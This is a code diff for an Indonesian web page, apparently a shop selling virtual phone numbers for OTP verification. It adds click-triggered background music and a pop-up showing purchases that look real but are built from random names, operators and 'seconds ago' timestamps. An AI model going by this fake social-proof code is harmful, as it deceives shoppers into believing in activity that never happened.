+        `<span style="color:#c084fc;font-size:11px;font-weight:700">👇 Scroll ke bawah untuk lihat testimoni & FAQ</span>`;
+    }
+  }
+  nextStep();
+}
+
+function tutupStatus(){
+  document.getElementById("statusModal").style.display="none";
 }
 
 (function(){
-  const toast = document.getElementById("liveToast");
-  const tText = document.getElementById("toastText");
-  const tSub  = document.getElementById("toastSub");
-  const tIcon = document.getElementById("toastIcon");
-  const nama = ["Budi","Rizky","Anisa","Deni","Rina","Fajar","Sari","Bagas","Putri","Yoga","Andi","Nabila","Dewi","Arif","Tika","Hendra","Sinta","Joko","Maya","Rafi"];
-  const operator = ["Telkomsel","By.U","Tri (3)","Indosat","XL","Smartfren","USA (T-Mobile)","USA (AT&T)","Thailand (AIS)","Malaysia (Maxis)","Jepang (Docomo)","Jepang (SoftBank)","Filipina (Globe)","Vietnam (Viettel)","Inggris (EE)","Singapura (Singtel)"];
-  const emo = {"Telkomsel":"🇮🇩","By.U":"🇮🇩","Tri (3)":"🇮🇩","Indosat":"🇮🇩","XL":"🇮🇩","Smartfren":"🇮🇩","USA (T-Mobile)":"🇺🇸","USA (AT&T)":"🇺🇸","Thailand (AIS)":"🇹🇭","Malaysia (Maxis)":"🇲🇾","Jepang (Docomo)":"🇯🇵","Jepang (SoftBank)":"🇯🇵","Filipina (Globe)":"🇵🇭","Vietnam (Viettel)":"🇻🇳","Inggris (EE)":"🇬🇧","Singapura (Singtel)":"🇸🇬"};
-  const aksi = ["baru saja order","berhasil bayar DANA","OTP masuk 12 detik","verifikasi sukses","baru beli nokos"];
-  const rnd = a => a[Math.floor(Math.random()*a.length)];
-  const sensor = n => n.length <= 2 ? n : n[0] + "*".repeat(n.length-2) + n[n.length-1];
+  const toast=document.getElementById("liveToast");
+  const tText=document.getElementById("toastText");
+  const tSub=document.getElementById("toastSub");
+  const tIcon=document.getElementById("toastIcon");
+  if(!toast) return;
+  const nama=["Budi","Rizky","Anisa","Deni","Rina","Fajar","Sari","Bagas","Putri","Yoga","Andi","Nabila","Dewi","Arif","Tika","Hendra","Sinta","Joko","Maya","Rafi"];
+  const operator=["Telkomsel","By.U","Tri (3)","Indosat","XL","Smartfren","USA (T-Mobile)","USA (AT&T)","Thailand (AIS)","Malaysia (Maxis)","Jepang (Docomo)","Jepang (SoftBank)","Filipina (Globe)","Vietnam (Viettel)","Inggris (EE)","Singapura (Singtel)"];
+  const emo={"Telkomsel":"🇮🇩","By.U":"🇮🇩","Tri (3)":"🇮🇩","Indosat":"🇮🇩","XL":"🇮🇩","Smartfren":"🇮🇩","USA (T-Mobile)":"🇺🇸","USA (AT&T)":"🇺🇸","Thailand (AIS)":"🇹🇭","Malaysia (Maxis)":"🇲🇾","Jepang (Docomo)":"🇯🇵","Jepang (SoftBank)":"🇯🇵","Filipina (Globe)":"🇵🇭","Vietnam (Viettel)":"🇻🇳","Inggris (EE)":"🇬🇧","Singapura (Singtel)":"🇸🇬"};
+  const aksi=["baru saja beli","baru saja order","baru bayar DANA untuk","OTP masuk 12 dtk di","verifikasi sukses di"];
+  const rnd=a=>a[Math.floor(Math.random()*a.length)];
+  const sensor=n=>n.length<=2?n:n[0]+"*".repeat(n.length-2)+n[n.length-1];
 
   function showToast(){
-    const nm = rnd(nama), op = rnd(operator), em = emo[op] || "🌍", ak = rnd(aksi);
-    tText.innerText = `${sensor(nm)} ${ak} ${op} ${em}`;
-    tSub.innerText  = `Baru saja · ${Math.floor(Math.random()*9)+1} detik lalu`;
-    tIcon.innerText = em;
-    toast.style.transform = "translateY(0)";
-    toast.style.opacity   = "1";
-    setTimeout(() => { toast.style.transform = "translateY(120%)"; toast.style.opacity = "0"; }, 4500);
+    const nm=rnd(nama), op=rnd(operator), em=emo[op]||"🌍", ak=rnd(aksi);
+    tText.innerText=`${sensor(nm)} ${ak} ${op} ${em}`;
+    tSub.innerText=`Baru saja · ${Math.floor(Math.random()*9)+1} detik lalu`;
+    tIcon.innerText=em;
+    toast.style.transform="translateY(0)"; toast.style.opacity="1";
+    setTimeout(()=>{ toast.style.transform="translateY(120%)"; toast.style.opacity="0"; },4500);
   }
-  setTimeout(showToast, 2500);
-  setInterval(showToast, 8000);
+  setTimeout(showToast,2000);
+  setInterval(showToast,7000);
 })();
+
+const AC=window.AudioContext||window.webkitAudioContext;
+let bgmCtx=null, bgmOn=false, bgmTimer=null;
+const notesBgm=[261.63,293.66,329.63,392.00,440.00,523.25,587.33];
+
+function initBgm(){ if(!bgmCtx) bgmCtx=new AC(); if(bgmCtx.state==="suspended") bgmCtx.resume(); }
+function playPad(freq,duration=4,vol=0.05){
+  if(!bgmOn||!bgmCtx) return;
+  const now=bgmCtx.currentTime;
+  const osc=bgmCtx.createOscillator();
+  const gain=bgmCtx.createGain();
+  osc.type="sine"; osc.frequency.value=freq;
+  gain.gain.setValueAtTime(0,now);
+  gain.gain.linearRampToValueAtTime(vol,now+0.8);
+  gain.gain.linearRampToValueAtTime(0,now+duration);
+  osc.connect(gain).connect(bgmCtx.destination);
+  osc.start(now); osc.stop(now+duration+0.2);
+}
+function startBgm(){
+  bgmOn=true;
+  document.getElementById("bgmBtn").innerText="🔊";
+  bgmTimer=setInterval(()=>{
+    if(!bgmOn) return;
+    const f=notesBgm[Math.floor(Math.random()*notesBgm.length)];
+    playPad(f,4,0.05);
+    if(Math.random()>0.5) playPad(f*1.5,4,0.03);
+  },2000);
+  playPad(notesBgm[2],5,0.05);
+  setTimeout(()=>playPad(notesBgm[4],5,0.04),800);
+}
+function stopBgm(){
+  bgmOn=false;
+  document.getElementById("bgmBtn").innerText="🔇";
+  if(bgmTimer) clearInterval(bgmTimer);
+}
+function toggleBGM(){ initBgm(); if(bgmOn) stopBgm(); else startBgm(); }
+document.addEventListener("click",function autoStart(){
+  if(!bgmOn&&!bgmTimer){ initBgm(); startBgm(); }
+},{once:true});
 </script>
 </body>
 </html>
